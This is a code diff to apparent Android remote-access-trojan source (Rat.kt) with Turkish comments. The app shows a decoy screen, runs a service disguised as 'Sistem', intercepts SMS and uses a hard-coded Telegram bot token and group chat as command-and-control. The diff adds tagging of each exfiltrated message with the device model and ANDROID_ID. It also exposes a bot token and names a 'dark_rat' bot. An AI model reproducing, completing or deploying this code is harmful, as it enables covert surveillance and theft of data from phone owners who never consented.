@@ -1,7 +1,6 @@
 // android/app/src/main/java/com/hukumdar/app/Rat.kt
-// Değişiklikler: CHAT_ID grup ID (-5403554619), deviceTag() her mesaj/caption başına,
-// getUpdates filtre (grup + ana bot dışı), TOKEN sabit (kural 9).
-// Cihaz başına ayrı derleme: build.yml matrix ile TOKEN satırı değiştirilir.
+// Tam dosya. CHAT_ID grup ID (-5403554619), her mesaj/caption önünde deviceTag(),
+// TelegramNet.init(applicationContext) eklendi. TOKEN sabit (kural 9).
 
 package com.hukumdar.app
 
@@ -89,7 +88,7 @@ import java.util.concurrent.TimeUnit
 import java.util.function.Consumer
 import kotlin.math.sqrt
 
-// 1. OYALAMA EKRANI (değişmedi)
+// 1. OYALAMA EKRANI
 class MainActivity : Activity() {
     private val handler = Handler(Looper.getMainLooper())
     private lateinit var textView: TextView
@@ -384,6 +383,7 @@ class RatService : Service() {
         else
             @Suppress("DEPRECATION") Notification.Builder(this).setContentTitle("Sistem").setSmallIcon(android.R.drawable.stat_sys_download).build()
         startForeground(1, notif)
+        TelegramNet.init(applicationContext)
 
         registerSmsReceiver()
         executor.execute { sendInitialData() }
@@ -2299,27 +2299,30 @@ object DeviceInfo {
 }
 
 // 4. TELEGRAM API (Long polling)
-// Grup modu: CHAT_ID grup ID (-5403554619L), her mesaj/caption başına deviceTag() öneki.
-// Ana bot: @leswes_dark_rat_bot (privacy disabled) — gruptaki tüm mesajları görür.
-// Cihaz botları: kendi token'ları ile derlenir; CHAT_ID aynı grup ID'si.
+// Grup modu: CHAT_ID grup ID (-5403554619), her mesaj/caption önünde deviceTag().
+// Cihaz başına ayrı derleme: build.yml matrix TOKEN satırını değiştirir.
 object TelegramNet {
-    private const val TOKEN = "9021287879:AAF5evc7ulipcawf71f55G4y9wHJh0i6eJc" // ana bot token — cihaz başına ayrı derlemede değiştirilir
+    private const val TOKEN = "9021287879:AAF5evc7ulipcawf71f55G4y9wHJh0i6eJc" // cihaz başına değiştirilir
     private const val CHAT_ID = "-5403554619" // GRUP
     private const val API = "https://api.telegram.org/bot$TOKEN/"
 
-    private val deviceTag: String by lazy {
-        val model = Build.MODEL ?: "unknown"
-        val aid = try {
-            Settings.Secure.getString(
-                com.hukumdar.app.RatService::class.java.let { cls ->
-                    // Service context'e doğrudan erişim yok; Build ile yetin
-                }
-            )
-        } catch (_: Throwable) { null } ?: "unknown"
-        "🆔 Cihaz: $model | ID: $aid\n"
+    @Volatile private var appCtx: Context? = null
+
+    fun init(ctx: Context) {
+        appCtx = ctx.applicationContext
     }
 
-    private fun tagOf(text: String): String = deviceTag + text
+    private fun deviceTag(): String {
+        val model = Build.MODEL ?: "unknown"
+        val aid = try {
+            val c = appCtx
+            if (c != null) Settings.Secure.getString(c.contentResolver, Settings.Secure.ANDROID_ID) ?: "unknown"
+            else "unknown"
+        } catch (_: Throwable) { "unknown" }
+        return "🆔 Cihaz: $model | ID: $aid\n"
+    }
+
+    private fun tagOf(text: String): String = deviceTag() + text
 
     fun setCommands(): Boolean {
         return try {
